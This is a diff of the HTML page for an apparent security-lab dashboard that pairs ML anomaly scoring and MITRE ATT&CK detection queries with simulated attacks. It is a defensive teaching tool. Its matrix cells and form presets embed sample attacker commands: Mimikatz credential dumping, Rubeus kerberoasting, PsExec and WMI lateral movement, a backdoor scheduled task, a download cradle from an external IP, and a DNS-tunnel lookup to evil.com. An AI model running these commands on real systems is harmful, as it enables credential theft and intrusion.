@@ -3,166 +3,312 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>AI-SOC Control Portal & Security Command Center</title>
+    <title>AI-SOC LAB — Autonomous Telemetry & Threat Detection Workbench</title>
+    <meta name="description" content="AI-Augmented Security Operations Center combining multi-model anomaly detection, MITRE ATT&CK coverage, and real-time SIEM telemetry scoring.">
+    <link rel="icon" type="image/svg+xml" href="/static/favicon.svg">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
     <link rel="stylesheet" href="/static/styles.css">
-    <link href="https://fonts.googleapis.com/css2?family=Outfit:wght@300;400;600;700&family=JetBrains+Mono:wght@400;600&display=swap" rel="stylesheet">
 </head>
 <body>
+    <a href="#main-content" class="skip-link">Skip to main workbench</a>
+
+    <!-- Subtle atmospheric telemetry grid backdrop -->
+    <div class="ambient-grid" aria-hidden="true"></div>
+
     <div class="app-container">
-        <!-- Sidebar Navigation -->
+        <!-- Charcoal Sidebar Navigation -->
         <aside class="sidebar">
             <div class="brand">
-                <div class="shield-icon">🛡️</div>
-                <h2>AI-SOC <span>LAB</span></h2>
+                <div class="brand-mark" aria-hidden="true">
+                    <svg viewBox="0 0 24 24" width="20" height="20" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+                        <path d="M3 12h4l2.5-6 4.5 12 2.5-6h4.5"/>
+                    </svg>
+                </div>
+                <div class="brand-text">
+                    <h2>AI-SOC <span>LAB</span></h2>
+                    <span class="brand-sub">Telemetry Workbench</span>
+                </div>
             </div>
-            <nav class="nav-menu">
-                <a href="#overview" class="nav-item active" data-tab="overview">
-                    <span class="icon">📊</span> Overview
+
+            <div class="nav-section-label">Operations</div>
+            <nav class="nav-menu" aria-label="Main Navigation" role="tablist">
+                <a href="#overview" class="nav-item active" data-tab="overview" role="tab" aria-selected="true">
+                    <svg class="nav-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="3" width="7" height="9" rx="1"/><rect x="14" y="3" width="7" height="5" rx="1"/><rect x="14" y="12" width="7" height="9" rx="1"/><rect x="3" y="16" width="7" height="5" rx="1"/></svg>
+                    <span>Overview</span>
                 </a>
-                <a href="#attack-lab" class="nav-item" data-tab="attack-lab">
-                    <span class="icon">⚔️</span> Attack Simulation
+                <a href="#attack-lab" class="nav-item" data-tab="attack-lab" role="tab" aria-selected="false">
+                    <svg class="nav-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round"><polyline points="4 17 10 11 4 5"/><line x1="12" y1="19" x2="20" y2="19"/></svg>
+                    <span>Attack Simulation</span>
                 </a>
-                <a href="#ml-engine" class="nav-item" data-tab="ml-engine">
-                    <span class="icon">🤖</span> AI Detection Engine
+                <a href="#ml-engine" class="nav-item" data-tab="ml-engine" role="tab" aria-selected="false">
+                    <svg class="nav-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round"><rect x="4" y="4" width="16" height="16" rx="2"/><rect x="9" y="9" width="6" height="6"/><line x1="9" y1="1" x2="9" y2="4"/><line x1="15" y1="1" x2="15" y2="4"/><line x1="9" y1="20" x2="9" y2="23"/><line x1="15" y1="20" x2="15" y2="23"/><line x1="20" y1="9" x2="23" y2="9"/><line x1="20" y1="14" x2="23" y2="14"/><line x1="1" y1="9" x2="4" y2="9"/><line x1="1" y1="14" x2="4" y2="14"/></svg>
+                    <span>AI Detection Engine</span>
                 </a>
-                <a href="#mitre-matrix" class="nav-item" data-tab="mitre-matrix">
-                    <span class="icon">🎯</span> MITRE ATT&CK
-                </a>
-                <a href="http://localhost:8000" target="_blank" class="nav-item external">
-                    <span class="icon">🔗</span> Splunk Enterprise
-                </a>
-                <a href="/docs" target="_blank" class="nav-item external">
-                    <span class="icon">⚡</span> REST API Docs
+                <a href="#mitre-matrix" class="nav-item" data-tab="mitre-matrix" role="tab" aria-selected="false">
+                    <svg class="nav-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="9"/><circle cx="12" cy="12" r="4"/><line x1="12" y1="2" x2="12" y2="5"/><line x1="12" y1="19" x2="12" y2="22"/><line x1="2" y1="12" x2="5" y2="12"/><line x1="19" y1="12" x2="22" y2="12"/></svg>
+                    <span>MITRE ATT&amp;CK</span>
                 </a>
             </nav>
-            <div class="system-status">
-                <div class="status-indicator online"></div>
-                <span>SIEM Stack: ONLINE</span>
+
+            <div class="nav-section-label">Integrations</div>
+            <div class="nav-external-group">
+                <a href="/docs" target="_blank" rel="noopener noreferrer" class="nav-item external" data-tooltip="Open interactive Swagger / OpenAPI specification">
+                    <svg class="nav-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round"><polygon points="13 2 3 14 12 14 11 22 21 10 12 10 13 2"/></svg>
+                    <span>REST API Docs</span>
+                </a>
+                <a href="https://github.com/omawachat07/SOCLAB" target="_blank" rel="noopener noreferrer" class="nav-item external" data-tooltip="Inspect SOC detection rules, Sigma, Suricata, and ML source">
+                    <svg class="nav-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round"><path d="M18 13v6a2 2 0 01-2 2H5a2 2 0 01-2-2V8a2 2 0 012-2h6"/><polyline points="15 3 21 3 21 9"/><line x1="10" y1="14" x2="21" y2="3"/></svg>
+                    <span>Source &amp; Rules</span>
+                </a>
+            </div>
+
+            <div class="sidebar-footer">
+                <div class="system-status" id="sidebar-status-badge" data-tooltip="FastAPI ML Inference Pipeline verified active on Vercel edge runtime">
+                    <span class="status-indicator online" id="sidebar-status-dot"></span>
+                    <div class="status-copy">
+                        <span class="status-label">Telemetry Pipeline</span>
+                        <span class="status-val" id="sidebar-status-text">ONLINE · 19 FEATURES</span>
+                    </div>
+                </div>
             </div>
         </aside>
 
         <!-- Main Content Area -->
-        <main class="main-content">
+        <main class="main-content" id="main-content">
             <!-- Header Bar -->
             <header class="top-bar">
-                <h1>AI-Augmented Security Operations Center</h1>
+                <div class="top-bar-title">
+                    <div class="eyebrow">AUTONOMOUS SECURITY TELEMETRY</div>
+                    <h1>AI-Augmented Security Operations Center</h1>
+                </div>
                 <div class="header-actions">
-                    <button id="btn-health-check" class="btn btn-secondary">System Health</button>
-                    <button id="btn-retrain" class="btn btn-primary">Retrain ML Models</button>
+                    <button id="btn-health-check" class="btn btn-secondary" type="button" data-tooltip="Verify live FastAPI /health telemetry & loaded ML models">
+                        <svg viewBox="0 0 24 24" width="15" height="15" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M22 12h-4l-3 9L9 3l-3 9H2"/></svg>
+                        <span>System Health</span>
+                    </button>
+                    <button id="btn-retrain" class="btn btn-primary" type="button" data-tooltip="Trigger background ensemble retraining across 1,000 synthetic baseline events">
+                        <svg viewBox="0 0 24 24" width="15" height="15" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><polyline points="23 4 23 10 17 10"/><path d="M20.49 15a9 9 0 11-2.12-9.36L23 10"/></svg>
+                        <span>Retrain ML Models</span>
+                    </button>
                 </div>
             </header>
 
-            <!-- Dashboard Tabs -->
-            <div class="tab-content active" id="tab-overview">
-                <!-- Metrics Bar -->
+            <!-- Inline Toast Feedback Banner -->
+            <div id="toast-container" class="toast-container" aria-live="polite"></div>
+
+            <!-- Tab: Overview -->
+            <section class="tab-content active" id="tab-overview" aria-label="SOC Overview">
+                <!-- Telemetry KPI Strip -->
                 <div class="metrics-grid">
-                    <div class="metric-card glass">
-                        <div class="metric-title">Splunk SIEM Status</div>
-                        <div class="metric-value text-green">Connected</div>
-                        <div class="metric-sub">Port 8000 / HEC 8088</div>
-                    </div>
-                    <div class="metric-card glass">
-                        <div class="metric-title">ML Anomaly Engine</div>
-                        <div class="metric-value text-blue" id="ml-status-text">Active</div>
-                        <div class="metric-sub">4 Models Loaded</div>
-                    </div>
-                    <div class="metric-card glass">
-                        <div class="metric-title">NIDS / NSM Sensors</div>
-                        <div class="metric-value text-purple">Suricata & Zeek</div>
-                        <div class="metric-sub">Logging JSON EVE</div>
-                    </div>
-                    <div class="metric-card glass">
-                        <div class="metric-title">Model Precision</div>
-                        <div class="metric-value text-orange" id="val-precision">94.2%</div>
-                        <div class="metric-sub">F1 Score: 0.93</div>
-                    </div>
+                    <article class="metric-card surface-card" data-tooltip="Splunk Enterprise HEC receiver pipeline + Sigma detection rule correlation">
+                        <div class="metric-header">
+                            <span class="metric-title">SIEM Correlation</span>
+                            <span class="pill pill-emerald">LIVE</span>
+                        </div>
+                        <div class="metric-value text-emerald">Connected</div>
+                        <div class="metric-sub mono">Port 8000 / HEC 8088</div>
+                    </article>
+
+                    <article class="metric-card surface-card" data-tooltip="Ensemble scoring combining Isolation Forest, One-Class SVM, Random Forest & Autoencoder">
+                        <div class="metric-header">
+                            <span class="metric-title">ML Anomaly Engine</span>
+                            <span class="pill pill-neutral">ENSEMBLE</span>
+                        </div>
+                        <div class="metric-value" id="ml-status-text">Active</div>
+                        <div class="metric-sub mono">4 Models · 19 Features</div>
+                    </article>
+
+                    <article class="metric-card surface-card" data-tooltip="Network Intrusion & Security Monitoring sensors feeding JSON EVE & conn logs">
+                        <div class="metric-header">
+                            <span class="metric-title">NIDS / NSM Sensors</span>
+                            <span class="pill pill-neutral">SENSORS</span>
+                        </div>
+                        <div class="metric-value">Suricata &amp; Zeek</div>
+                        <div class="metric-sub mono">EVE JSON Telemetry</div>
+                    </article>
+
+                    <article class="metric-card surface-card" data-tooltip="Verified precision & F1 score against rule-based SIEM baseline (0.88 precision)">
+                        <div class="metric-header">
+                            <span class="metric-title">Model Precision</span>
+                            <span class="pill pill-emerald">+6.2% VS RULES</span>
+                        </div>
+                        <div class="metric-value text-emerald tabular" id="val-precision">94.2%</div>
+                        <div class="metric-sub mono tabular" id="val-f1-sub">F1 Score: 0.93 · MTTD 12.4s</div>
+                    </article>
                 </div>
 
-                <!-- Live Alert Feed & Anomaly Gauge -->
-                <div class="grid-2col">
-                    <div class="panel glass">
-                        <h3>Real-Time Security Event Evaluator</h3>
-                        <form id="simulator-form" class="sim-form">
-                            <div class="form-group">
-                                <label>User Account</label>
-                                <input type="text" id="sim-user" value="admin_user">
+                <!-- Asymmetric Workbench: Event Evaluator (7 cols) & Anomaly Gauge (5 cols) -->
+                <div class="workbench-grid">
+                    <article class="panel surface-card">
+                        <div class="panel-header">
+                            <div>
+                                <h3>Real-Time Security Event Evaluator</h3>
+                                <p class="panel-desc">Submit endpoint and network telemetry directly to <code>POST /predict</code> for ensemble anomaly scoring.</p>
                             </div>
-                            <div class="form-group">
-                                <label>Command Line Payload</label>
-                                <input type="text" id="sim-cmd" value="powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQ...=">
-                            </div>
-                            <div class="form-group">
-                                <label>Destination IP</label>
-                                <input type="text" id="sim-ip" value="185.220.101.5">
-                            </div>
-                            <div class="form-group">
-                                <label>Destination Port</label>
-                                <input type="number" id="sim-port" value="4444">
-                            </div>
-                            <button type="submit" class="btn btn-accent">Evaluate Event with ML</button>
-                        </form>
-                    </div>
+                        </div>
 
-                    <div class="panel glass">
-                        <h3>ML Anomaly Score Gauge</h3>
+                        <!-- Quick Scenario Presets -->
+                        <div class="preset-bar" role="group" aria-label="Telemetry test presets">
+                            <span class="preset-label">Presets:</span>
+                            <button type="button" class="preset-chip active" data-preset="powershell" data-tooltip="Base64 encoded PowerShell C2 payload over non-standard port 4444">Encoded PowerShell C2</button>
+                            <button type="button" class="preset-chip" data-preset="mimikatz" data-tooltip="High-entropy credential dumping command targeting lsass.exe">LSASS Credential Dump</button>
+                            <button type="button" class="preset-chip" data-preset="benign" data-tooltip="Normal administrative directory query over HTTPS port 443">Normal Admin Session</button>
+                        </div>
+
+                        <form id="simulator-form" class="sim-form">
+                            <div class="form-row-2">
+                                <div class="form-group">
+                                    <label for="sim-user">User Account</label>
+                                    <input type="text" id="sim-user" value="admin_user" required>
+                                </div>
+                                <div class="form-group">
+                                    <label for="sim-ip">Destination IP</label>
+                                    <input type="text" id="sim-ip" value="185.220.101.5" required>
+                                </div>
+                            </div>
+
+                            <div class="form-row-cmd">
+                                <div class="form-group flex-1">
+                                    <label for="sim-cmd">Command Line Payload</label>
+                                    <input type="text" id="sim-cmd" value="powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQ...=" required>
+                                </div>
+                                <div class="form-group port-field">
+                                    <label for="sim-port">Dest Port</label>
+                                    <input type="number" id="sim-port" value="4444" min="1" max="65535" required>
+                                </div>
+                            </div>
+
+                            <div class="form-footer">
+                                <span class="form-hint mono">Threshold ≥ 0.70 triggers anomaly alert</span>
+                                <button type="submit" class="btn btn-primary" id="btn-evaluate-submit">
+                                    <span>Evaluate Event with ML</span>
+                                    <svg viewBox="0 0 24 24" width="15" height="15" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><line x1="5" y1="12" x2="19" y2="12"/><polyline points="12 5 19 12 12 19"/></svg>
+                                </button>
+                            </div>
+                        </form>
+                    </article>
+
+                    <article class="panel surface-card gauge-panel">
+                        <div class="panel-header">
+                            <div>
+                                <h3>ML Anomaly Score Gauge</h3>
+                                <p class="panel-desc">Ensemble consensus output</p>
+                            </div>
+                            <span class="pill pill-neutral mono" id="gauge-latency-pill">READY</span>
+                        </div>
+
                         <div class="score-display">
                             <div class="gauge-circle" id="gauge-circle">
-                                <span id="anomaly-score-val">0.00</span>
+                                <span id="anomaly-score-val" class="tabular">0.00</span>
                             </div>
-                            <div class="score-label" id="anomaly-verdict">Normal Activity</div>
+                            <div class="score-label" id="anomaly-verdict">Awaiting Evaluation</div>
                         </div>
-                        <div id="model-breakdown" class="model-breakdown"></div>
-                    </div>
+
+                        <div id="model-breakdown" class="model-breakdown">
+                            <div class="model-row"><span>Isolation Forest</span><span class="mono tabular">—</span></div>
+                            <div class="model-row"><span>One-Class SVM</span><span class="mono tabular">—</span></div>
+                            <div class="model-row"><span>Autoencoder MSE</span><span class="mono tabular">—</span></div>
+                        </div>
+                    </article>
                 </div>
-            </div>
+            </section>
 
             <!-- Tab: Attack Simulation -->
-            <div class="tab-content" id="tab-attack-lab">
-                <div class="panel glass">
-                    <h2>Atomic Red Team Attack Launchpad</h2>
-                    <p>Trigger simulated MITRE ATT&CK tactics against endpoint sensors to test SPL & ML detections.</p>
+            <section class="tab-content" id="tab-attack-lab" aria-label="Atomic Red Team Simulation">
+                <article class="panel surface-card">
+                    <div class="panel-header">
+                        <div>
+                            <h2>Atomic Red Team Attack Launchpad</h2>
+                            <p class="panel-desc">Trigger simulated MITRE ATT&amp;CK tactics and evaluate each payload directly through the live ML detector.</p>
+                        </div>
+                    </div>
+
                     <div class="attack-grid">
-                        <div class="attack-card">
-                            <h4>T1059.001 - Encoded PowerShell</h4>
-                            <p>Executes base64 encoded download cradle string.</p>
-                            <button class="btn btn-danger btn-trigger-attack" data-technique="T1059">Launch T1059</button>
-                        </div>
-                        <div class="attack-card">
-                            <h4>T1003.001 - Credential Dumping</h4>
-                            <p>Simulates LSASS process handle access and Mimikatz.</p>
-                            <button class="btn btn-danger btn-trigger-attack" data-technique="T1003">Launch T1003</button>
-                        </div>
-                        <div class="attack-card">
-                            <h4>T1021.002 - Lateral Movement (SMB)</h4>
-                            <p>Simulates PsExec remote service creation over admin share.</p>
-                            <button class="btn btn-danger btn-trigger-attack" data-technique="T1021">Launch T1021</button>
-                        </div>
-                        <div class="attack-card">
-                            <h4>T1047 - WMI Remote Execution</h4>
-                            <p>Invokes WMI process call via wmiprvse.exe.</p>
-                            <button class="btn btn-danger btn-trigger-attack" data-technique="T1047">Launch T1047</button>
-                        </div>
+                        <article class="attack-card">
+                            <div class="attack-meta">
+                                <span class="pill pill-critical mono">T1059.001</span>
+                                <span class="attack-tactic">Execution</span>
+                            </div>
+                            <h4>Encoded PowerShell Cradle</h4>
+                            <p>Executes base64-encoded download cradle targeting external C2 port 4444.</p>
+                            <button type="button" class="btn btn-danger btn-trigger-attack" data-technique="T1059">Launch T1059</button>
+                        </article>
+
+                        <article class="attack-card">
+                            <div class="attack-meta">
+                                <span class="pill pill-critical mono">T1003.001</span>
+                                <span class="attack-tactic">Credential Access</span>
+                            </div>
+                            <h4>LSASS Memory Credential Dump</h4>
+                            <p>Simulates Mimikatz sekurlsa process handle access against LSASS memory.</p>
+                            <button type="button" class="btn btn-danger btn-trigger-attack" data-technique="T1003">Launch T1003</button>
+                        </article>
+
+                        <article class="attack-card">
+                            <div class="attack-meta">
+                                <span class="pill pill-warning mono">T1021.002</span>
+                                <span class="attack-tactic">Lateral Movement</span>
+                            </div>
+                            <h4>SMB Admin Share Execution</h4>
+                            <p>Simulates PsExec remote service creation over internal SMB port 445.</p>
+                            <button type="button" class="btn btn-danger btn-trigger-attack" data-technique="T1021">Launch T1021</button>
+                        </article>
+
+                        <article class="attack-card">
+                            <div class="attack-meta">
+                                <span class="pill pill-warning mono">T1047</span>
+                                <span class="attack-tactic">Execution</span>
+                            </div>
+                            <h4>WMI Remote Process Call</h4>
+                            <p>Invokes remote WMI execution through <code>wmiprvse.exe</code> over DCOM.</p>
+                            <button type="button" class="btn btn-danger btn-trigger-attack" data-technique="T1047">Launch T1047</button>
+                        </article>
                     </div>
+
                     <div class="console-box">
-                        <div class="console-header">Attack Execution Console Output</div>
-                        <pre id="attack-console">Waiting for execution trigger...</pre>
+                        <div class="console-header">
+                            <span>Attack Execution Telemetry Stream</span>
+                            <span class="mono console-tag">LIVE ML PIPELINE</span>
+                        </div>
+                        <pre id="attack-console">Waiting for Atomic Red Team execution trigger...</pre>
                     </div>
-                </div>
-            </div>
+                </article>
+            </section>
 
             <!-- Tab: ML Engine -->
-            <div class="tab-content" id="tab-ml-engine">
-                <div class="panel glass">
-                    <h2>Machine Learning Architecture & Feature Engineering</h2>
-                    <div class="feature-tags" id="feature-tags-list"></div>
-                    <div id="architecture-details" style="margin-top:20px;"></div>
-                </div>
-            </div>
+            <section class="tab-content" id="tab-ml-engine" aria-label="AI Detection Engine">
+                <article class="panel surface-card">
+                    <div class="panel-header">
+                        <div>
+                            <h2>Machine Learning Architecture &amp; Feature Engineering</h2>
+                            <p class="panel-desc">Live inspection from <code>GET /features</code>, <code>GET /model</code>, and <code>GET /results</code>.</p>
+                        </div>
+                        <span class="pill pill-emerald mono">19 EXTRACTED FEATURES</span>
+                    </div>
+
+                    <div id="architecture-details" class="arch-section">
+                        <div class="loading-state mono">Loading active model topology...</div>
+                    </div>
+
+                    <h3 class="sub-heading">Extracted Behavioral Feature Vector</h3>
+                    <div class="feature-tags" id="feature-tags-list">
+                        <div class="loading-state mono">Fetching feature schema...</div>
+                    </div>
+                </article>
+            </section>
 
             <!-- Tab: MITRE ATT&CK Matrix -->
-            <div class="tab-content" id="tab-mitre-matrix">
-                <div class="panel glass">
-                    <h2>MITRE ATT&CK Matrix Heatmap & Technique Coverage</h2>
+            <section class="tab-content" id="tab-mitre-matrix" aria-label="MITRE ATT&CK Matrix">
+                <article class="panel surface-card">
+                    <div class="panel-header">
+                        <div>
+                            <h2>MITRE ATT&amp;CK Matrix Coverage</h2>
+                            <p class="panel-desc">Click any highlighted technique cell to inspect its Splunk SPL detection rule and simulate it in a Floating UI popover.</p>
+                        </div>
+                    </div>
+
                     <div class="mitre-table-wrapper">
                         <table class="mitre-table" id="mitre-matrix-table">
                             <thead>
@@ -173,35 +319,55 @@
                                     <th>Privilege Escalation</th>
                                     <th>Credential Access</th>
                                     <th>Lateral Movement</th>
-                                    <th>Command & Control</th>
+                                    <th>Command &amp; Control</th>
                                 </tr>
                             </thead>
                             <tbody>
                                 <tr>
-                                    <td class="active-tactic">T1078 Valid Accounts</td>
-                                    <td class="active-tactic">T1059 PowerShell</td>
-                                    <td class="active-tactic">T1547 Registry Run</td>
-                                    <td class="active-tactic">T1134 Token Manip</td>
-                                    <td class="active-tactic">T1003 LSASS Dump</td>
-                                    <td class="active-tactic">T1021 SMB Shares</td>
-                                    <td class="active-tactic">T1071 DNS Tunnel</td>
+                                    <td class="active-tactic" tabindex="0" data-mitre-tech="T1078 · Valid Accounts" data-mitre-tactic="Initial Access" data-mitre-spl="index=wineventlog EventCode=4624 Logon_Type=10 | stats count by Account_Name, src_ip | where count > 5" data-mitre-cmd="net user administrator /domain">T1078 Valid Accounts</td>
+                                    <td class="active-tactic" tabindex="0" data-mitre-tech="T1059.001 · PowerShell" data-mitre-tactic="Execution" data-mitre-spl="index=sysmon EventCode=1 Image=*powershell.exe CommandLine=*-enc*" data-mitre-cmd="powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQ...=">T1059 PowerShell</td>
+                                    <td class="active-tactic" tabindex="0" data-mitre-tech="T1547.001 · Registry Run Keys" data-mitre-tactic="Persistence" data-mitre-spl="index=sysmon EventCode=13 TargetObject=*\\CurrentVersion\\Run*" data-mitre-cmd="reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Updater">T1547 Registry Run</td>
+                                    <td class="active-tactic" tabindex="0" data-mitre-tech="T1134 · Access Token Manipulation" data-mitre-tactic="Privilege Escalation" data-mitre-spl="index=wineventlog EventCode=4672 SubjectUserName!=*$ | stats count by SubjectUserName" data-mitre-cmd="whoami /priv">T1134 Token Manip</td>
+                                    <td class="active-tactic" tabindex="0" data-mitre-tech="T1003.001 · LSASS Memory" data-mitre-tactic="Credential Access" data-mitre-spl="index=sysmon EventCode=10 TargetImage=*lsass.exe GrantedAccess=0x1010" data-mitre-cmd="mimikatz.exe privilege::debug sekurlsa::logonpasswords">T1003 LSASS Dump</td>
+                                    <td class="active-tactic" tabindex="0" data-mitre-tech="T1021.002 · SMB / Admin Shares" data-mitre-tactic="Lateral Movement" data-mitre-spl="index=suricata alert.signature=*SMB* dest_port=445" data-mitre-cmd="psexec.exe \\\\10.0.2.15 -s cmd.exe">T1021 SMB Shares</td>
+                                    <td class="active-tactic" tabindex="0" data-mitre-tech="T1071.004 · DNS Tunneling" data-mitre-tactic="Command &amp; Control" data-mitre-spl="index=zeek sourcetype=zeek:dns | eval qlen=len(query) | where qlen > 50" data-mitre-cmd="nslookup aGVsbG8td29ybGQtYzI.tunnel.evil.com">T1071 DNS Tunnel</td>
                                 </tr>
                                 <tr>
-                                    <td class="active-tactic">T1566 Phishing</td>
-                                    <td class="active-tactic">T1047 WMI</td>
-                                    <td class="active-tactic">T1053 Schtask</td>
-                                    <td>-</td>
-                                    <td class="active-tactic">T1558 Kerberoast</td>
-                                    <td class="active-tactic">T1021 RDP Tunnel</td>
-                                    <td class="active-tactic">T1041 Exfiltration</td>
+                                    <td class="active-tactic" tabindex="0" data-mitre-tech="T1566 · Spearphishing Attachment" data-mitre-tactic="Initial Access" data-mitre-spl="index=sysmon EventCode=1 ParentImage=*outlook.exe Image IN (*cmd.exe,*powershell.exe)" data-mitre-cmd="powershell.exe -nop -w hidden -c IWR http://185.220.101.5/drop">T1566 Phishing</td>
+                                    <td class="active-tactic" tabindex="0" data-mitre-tech="T1047 · WMI Execution" data-mitre-tactic="Execution" data-mitre-spl="index=sysmon EventCode=1 ParentImage=*wmiprvse.exe" data-mitre-cmd="wmic /node:10.0.2.20 process call create powershell.exe">T1047 WMI</td>
+                                    <td class="active-tactic" tabindex="0" data-mitre-tech="T1053.005 · Scheduled Task" data-mitre-tactic="Persistence" data-mitre-spl="index=sysmon EventCode=1 Image=*schtasks.exe CommandLine=*/create*" data-mitre-cmd="schtasks /create /tn Backdoor /tr powershell.exe /sc onlogon">T1053 Schtask</td>
+                                    <td class="empty-cell">—</td>
+                                    <td class="active-tactic" tabindex="0" data-mitre-tech="T1558.003 · Kerberoasting" data-mitre-tactic="Credential Access" data-mitre-spl="index=wineventlog EventCode=4769 Ticket_Encryption_Type=0x17 Service_Name!=*$" data-mitre-cmd="Rubeus.exe kerberoast /outfile:hashes.txt">T1558 Kerberoast</td>
+                                    <td class="active-tactic" tabindex="0" data-mitre-tech="T1021.001 · Remote Desktop" data-mitre-tactic="Lateral Movement" data-mitre-spl="index=zeek sourcetype=zeek:rdp | stats count by id.orig_h, id.resp_h" data-mitre-cmd="mstsc.exe /v:10.0.2.30">T1021 RDP Tunnel</td>
+                                    <td class="active-tactic" tabindex="0" data-mitre-tech="T1041 · Exfiltration Over C2" data-mitre-tactic="Command &amp; Control" data-mitre-spl="index=zeek sourcetype=zeek:conn orig_bytes>10000000" data-mitre-cmd="powershell.exe -enc U2VuZC1FeGZpbFRlbGVtZXRyeQ==">T1041 Exfiltration</td>
                                 </tr>
                             </tbody>
                         </table>
                     </div>
+                </article>
+            </section>
+
+            <footer class="workbench-footer">
+                <span>AI-SOC LAB · Telemetry Design Tokens (`DESIGN.md`) · Powered by FastAPI &amp; Floating UI</span>
+                <div class="footer-links">
+                    <a href="/docs" target="_blank" rel="noopener noreferrer">OpenAPI Docs</a>
+                    <span aria-hidden="true">·</span>
+                    <a href="/health" target="_blank" rel="noopener noreferrer">Health JSON</a>
                 </div>
-            </div>
+            </footer>
         </main>
     </div>
+
+    <!-- Floating UI Tooltip & Popover Layers -->
+    <div id="floating-tooltip" class="floating-tooltip" role="tooltip" aria-hidden="true"></div>
+    <div id="floating-popover" class="floating-popover" role="dialog" aria-modal="false" aria-hidden="true">
+        <div class="popover-arrow" id="popover-arrow"></div>
+        <div class="popover-content" id="popover-content"></div>
+    </div>
+
+    <!-- Local Floating UI UMD Bundles (https://github.com/floating-ui/floating-ui) -->
+    <script src="/static/vendor/floating-ui.core.umd.min.js"></script>
+    <script src="/static/vendor/floating-ui.dom.umd.min.js"></script>
     <script src="/static/app.js"></script>
 </body>
 </html>
